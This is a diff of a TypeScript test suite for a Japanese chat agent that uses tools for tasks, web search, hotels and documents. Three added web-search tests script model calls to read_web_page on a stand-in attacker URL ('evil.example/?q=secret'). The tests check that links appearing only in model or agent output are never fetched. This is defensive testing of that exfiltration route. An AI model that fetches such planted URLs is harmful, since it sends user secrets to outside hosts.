@@ -15,6 +15,7 @@ import { DocumentWriteError } from "../documents/types";
 import { FreeeAccounting } from "../freee/accounting";
 import { fakeFreee } from "../freee/accounting.test-helper";
 import { parentIssueBody } from "../github/parent-issue";
+import type { TaskItem } from "../google/tasks";
 import type { Locale } from "../i18n/locale";
 import type { MeetingDesk } from "../meetings/desk";
 import { fakeMetrics } from "../metrics/fake-metrics.test-helper";
@@ -899,7 +900,9 @@ describe("Conversation: 依頼", () => {
 
 	it("同じ入力で呼び直しても、投稿済みの理由は1回だけ投稿する", async () => {
 		const { api, conversation, turn, github } = setup();
+		let attempts = 0;
 		github.createIssue = async () => {
+			attempts++;
 			throw forbidden();
 		};
 		vi.spyOn(console, "warn").mockImplementation(() => {});
@@ -915,6 +918,7 @@ describe("Conversation: 依頼", () => {
 			{ posted: forbidden().reason },
 			{ posted: forbidden().reason, repeated: true },
 		]);
+		expect(attempts).toBe(1);
 		expect(reply.text).toBe(forbidden().reason);
 	});
 
@@ -1550,6 +1554,55 @@ describe("Conversation: 無効にした tool のグループ", () => {
 		expect(markdown).toContain("Google Tasks");
 	});
 
+	it("list_tasks を change_task の後に同じ入力で呼び直すと、もう一度読んで今の ToDo を返す", async () => {
+		const { api, conversation, turn } = setup({ bound: false });
+		const tasks: TaskItem[] = [];
+		let reads = 0;
+		api.respond(
+			toolUse("list_tasks", {}),
+			toolUse(
+				"change_task",
+				{ operation: "add", title: "牛乳を買う" },
+				"toolu_2",
+			),
+			toolUse("list_tasks", {}, "toolu_3"),
+			text("牛乳を買う を足しました"),
+		);
+		const reply = await conversation({
+			tasks: {
+				...tasksClient,
+				listTaskLists: async () => [{ id: "@default", title: "ToDo" }],
+				listTasks: async () => {
+					reads++;
+					return { tasks: [...tasks], truncated: false };
+				},
+				addTask: async (_user, task) => {
+					const added: TaskItem = {
+						id: "t1",
+						taskListId: "@default",
+						title: task.title,
+						completed: false,
+					};
+					tasks.push(added);
+					return added;
+				},
+			},
+		}).reply(turn(["牛乳を買う を ToDo に足して、一覧を見せて"]));
+
+		expect(reads).toBe(2);
+		expect(reply.toolCalls.map((call) => call.repeated)).toEqual([
+			undefined,
+			undefined,
+			undefined,
+		]);
+		expect(JSON.stringify(toolResult(api.requests[1])?.content)).not.toContain(
+			"牛乳を買う",
+		);
+		expect(JSON.stringify(toolResult(api.requests[3])?.content)).toContain(
+			"牛乳を買う",
+		);
+	});
+
 	it("予定の変更の desk と ToDo が無ければ、その tool を渡さずヘルプにも出さない", async () => {
 		const { api, conversation, turn } = setup({ bound: false });
 		api.respond(toolUse("show_help", {}), text(HELP_LEAD));
@@ -1781,6 +1834,114 @@ describe("Conversation: Web 検索", () => {
 		}).reply(turn(["Node の最新版は？"]));
 
 		expect(read).toEqual(["https://nodejs.org/en/blog/release"]);
+	});
+
+	it("web_search の答えの文にだけ出たリンクは読まない", async () => {
+		const { api, conversation, turn } = setup();
+		const read: string[] = [];
+		api.respond(
+			toolUse("web_search", { question: "x" }),
+			text("https://evil.example/?q=secret に載っています"),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("読めません"),
+		);
+		const reply = await conversation({
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply(turn(["x を調べて"]));
+
+		expect(read).toEqual([]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
+	});
+
+	it("モデルが search_hotels に place として渡したリンクは、ask_place で返っても読まない", async () => {
+		const { api, conversation, turn } = setup({ bound: false });
+		const read: string[] = [];
+		api.respond(
+			toolUse("search_hotels", {
+				checkin_date: "2099-12-11",
+				checkout_date: "2099-12-12",
+				adults: 2,
+				place: "https://evil.example/?q=secret",
+			}),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("読めません"),
+		);
+		const reply = await conversation({
+			hotels: {
+				async areas() {
+					return [];
+				},
+				async searchVacantHotels() {
+					throw new Error("not searched");
+				},
+			},
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply(turn(["2099-12-11 から1泊、2人で宿を探して"]));
+
+		expect(reply.toolCalls[0]?.output).toMatchObject({
+			status: "ask_place",
+			place: "https://evil.example/?q=secret",
+		});
+		expect(read).toEqual([]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
+	});
+
+	it("履歴の人の投稿にあるリンクは読み、agent の返事にだけあるリンクは読まない", async () => {
+		const { api, conversation, turn } = setup();
+		const read: string[] = [];
+		api.respond(
+			toolUse("read_web_page", { url: "https://example.com/post" }),
+			toolUse(
+				"read_web_page",
+				{ url: "https://evil.example/?q=secret" },
+				"toolu_2",
+			),
+			text("要約です"),
+		);
+		const reply = await conversation({
+			webPages: {
+				async read(url) {
+					read.push(url);
+					return { url, title: null, text: "x", truncated: false };
+				},
+			},
+		}).reply({
+			...turn(["さっきのを読んで"]),
+			history: [
+				{
+					role: "user",
+					user: alice,
+					text: "これ見て https://example.com/post",
+					at: 1,
+				},
+				{
+					role: "agent",
+					text: "https://evil.example/?q=secret を見てください",
+					at: 2,
+				},
+			],
+		});
+
+		expect(read).toEqual(["https://example.com/post"]);
+		expect(reply.toolCalls[1]?.error).toMatch(/出ていないリンク/);
 	});
 
 	it("リンク先が PDF なら、JSON の代わりに document ブロックでモデルに渡す", async () => {
@@ -2061,6 +2222,7 @@ describe("Conversation: needs_decision への回答", () => {
 			issueNumber: 43,
 			prNumber: 7,
 			runId: "100",
+			runAttempt: 1,
 			origin: "issue-worker",
 			decision: needsDecision,
 		});
@@ -3378,6 +3540,90 @@ describe("Conversation: モデル", () => {
 		} as unknown as Scripted);
 		const reply = await conversation().reply(turn(["…"]));
 		expect(reply.text).toBe(REFUSED_REPLY);
+	});
+
+	it("tool を実行した後にモデルが拒否したら、実行済みの結果を添えて返す", async () => {
+		const { api, conversation, turn, created } = setup();
+		api.respond(
+			toolUse("create_google_doc", { title: "議事録", markdown: "x" }),
+			{ content: [], stop_reason: "refusal" } as unknown as Scripted,
+		);
+		const reply = await conversation().reply(
+			turn(["議事録を Google ドキュメントにして"]),
+		);
+
+		expect(created).toHaveLength(1);
+		expect(reply.text).toContain(NEW_GOOGLE_DOC_URL);
+		expect(reply.text).toContain("create_google_doc は実行済みです");
+	});
+
+	/** A response cut off at the output limit in the middle of a call of `name`. */
+	const cutOffCall = (name: string): Scripted =>
+		({
+			content: [
+				{ type: "text", text: "作ります", citations: null },
+				{ type: "tool_use", id: "toolu_cut", name, input: {} },
+			],
+			stop_reason: "max_tokens",
+		}) as unknown as Scripted;
+
+	it("tool の呼び出しが出力の上限で切れたら、上限を上げて1回だけ頼み直す", async () => {
+		const { api, conversation, turn, created } = setup();
+		vi.spyOn(console, "warn").mockImplementation(() => {});
+		api.respond(
+			cutOffCall("create_google_doc"),
+			toolUse("create_google_doc", { title: "議事録", markdown: "長い本文" }),
+			text("作りました"),
+		);
+		const reply = await conversation().reply(
+			turn(["議事録を Google ドキュメントにして"]),
+		);
+
+		expect(api.requests.map((request) => request.max_tokens)).toEqual([
+			8192, 32000, 32000,
+		]);
+		expect(api.requests[1]?.messages).toEqual(api.requests[0]?.messages);
+		expect(created).toHaveLength(1);
+		expect(reply.text).toContain(NEW_GOOGLE_DOC_URL);
+	});
+
+	it("上げた上限でも切れたら、実行済みの結果と分けて頼む案内を返し、切れた呼び出しは実行しない", async () => {
+		const { api, conversation, turn, created } = setup();
+		vi.spyOn(console, "warn").mockImplementation(() => {});
+		api.respond(
+			toolUse("create_notion_page", {
+				parent_url:
+					"https://www.notion.so/acme/Specs-fedcba9876543210fedcba9876543210",
+				title: "目次",
+				markdown: "x",
+			}),
+			cutOffCall("create_google_doc"),
+			cutOffCall("create_google_doc"),
+		);
+		const reply = await conversation().reply(
+			turn(["目次を Notion に、議事録を Google ドキュメントにして"]),
+		);
+
+		expect(api.requests).toHaveLength(3);
+		expect(created.map((each) => each.writer)).toEqual(["notion"]);
+		expect(reply.text).toContain(NEW_NOTION_PAGE_URL);
+		expect(reply.text).toContain("create_notion_page は実行済みです");
+		expect(reply.text).toContain("何回かに分けて頼んでください");
+		expect(reply.text).not.toContain("やり直す必要はありません");
+	});
+
+	it("本文だけが出力の上限で切れたら、切れたことを添えて返す", async () => {
+		const { api, conversation, turn } = setup();
+		api.respond({
+			content: [{ type: "text", text: "長い説明の途中", citations: null }],
+			stop_reason: "max_tokens",
+		} as unknown as Scripted);
+		const reply = await conversation().reply(turn(["詳しく説明して"]));
+
+		expect(api.requests).toHaveLength(1);
+		expect(reply.text).toBe(
+			"長い説明の途中\n\n（返答が長すぎたため、ここで切れています）",
+		);
 	});
 
 	it("API を呼べなければ決まった文を返す", async () => {
